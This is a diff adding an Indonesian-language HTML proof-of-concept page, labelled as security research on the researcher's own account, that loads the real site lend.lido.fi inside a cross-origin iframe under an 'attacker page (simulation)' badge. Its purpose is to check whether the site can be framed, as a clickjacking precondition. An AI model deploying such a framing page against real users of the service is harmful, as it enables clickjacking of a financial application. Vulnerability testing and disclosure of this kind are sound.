@@ -1,0 +1,21 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<title>PoC Frame — Uji Clickjacking Lido Lend (riset keamanan, akun uji sendiri)</title>
+<style>
+  body { font-family: sans-serif; margin: 16px; }
+  .frame-wrap { position: relative; width: 100%; max-width: 1100px; height: 640px; border: 3px solid #c0392b; }
+  iframe { width: 100%; height: 100%; border: 0; }
+  .badge { position: absolute; top: 8px; right: 8px; background: #c0392b; color: #fff; padding: 4px 10px; font-weight: bold; z-index: 5; }
+</style>
+</head>
+<body>
+<h1>PoC: lend.lido.fi di dalam iframe lintas origin</h1>
+<p>Halaman ini milik peneliti. Jika aplikasi Lido Lend tampil dan bisa dioperasikan di dalam bingkai merah di bawah, berarti situs mengizinkan framing dari origin mana pun (frame-ancestors *).</p>
+<div class="frame-wrap">
+  <div class="badge">HALAMAN PENYERANG (simulasi)</div>
+  <iframe src="https://lend.lido.fi/" title="Lido Lend framed"></iframe>
+</div>
+</body>
+</html>
